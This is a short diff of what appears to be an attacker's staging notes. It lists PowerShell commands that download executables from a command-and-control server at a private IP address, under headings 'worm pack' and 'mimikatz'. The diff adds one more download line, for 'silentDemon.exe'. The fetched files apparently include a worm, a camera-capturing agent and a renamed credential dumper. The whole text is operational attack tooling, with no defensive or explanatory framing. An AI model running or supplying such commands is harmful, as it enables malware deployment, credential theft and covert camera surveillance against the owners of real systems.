@@ -1,6 +1,7 @@
 worm pack:
 iwr "http://172.16.50.169:8080/C2-app/PS1-er/GO-CRAZY/goCrazyNoisey.exe" -o goCrazyNoisey.exe;
 iwr "http://172.16.50.169:8080/C2-app/PY-er/CAM/EXE-er/camGobblerAgent.exe" -o camGobblerAgent.exe
+iwr "http://172.16.50.169:8080/C2-app/PY-er/C2/EXE-er/silentDemon.exe" -o silentDemon.exe
 
 mimikatz:
 iwr "http://172.16.50.169:8080/LeatherJacket.exe" -o LeatherJacket.exe
